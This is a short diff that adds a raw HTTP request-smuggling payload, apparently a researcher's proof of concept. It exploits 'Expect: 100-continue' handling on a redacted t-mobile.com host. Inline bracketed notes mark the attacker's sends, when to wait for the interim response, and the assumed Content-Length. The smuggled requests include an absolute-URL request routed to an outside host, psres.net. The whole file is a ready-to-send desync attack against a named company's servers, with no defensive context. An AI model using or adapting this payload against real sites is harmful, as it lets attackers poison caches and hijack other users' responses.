@@ -1,0 +1,14 @@
+{[!!!attacker!!!]GET /logout HTTP/1.1
+Host: <redacted>.t-mobile.com
+Expect: 100-continue
+Content-Length: 89[!!!"hard way" - assumes we know length of injected headers!!!]
+
+}[!!!wait to send body!!!][!!!recv 100 continue response!!!]{[!!!attacker!!!]GET /logout HTTP/1.1
+Host: <redacted>.t-mobile.com
+Content-Length: 91
+
+Get / HTTP/1.1
+Host: <redacted>.t-mobile.com
+
+GET http://psres.net/assets HTTP/1.1
+X: y}[!!!recv response 1 & 2 here!!!]{
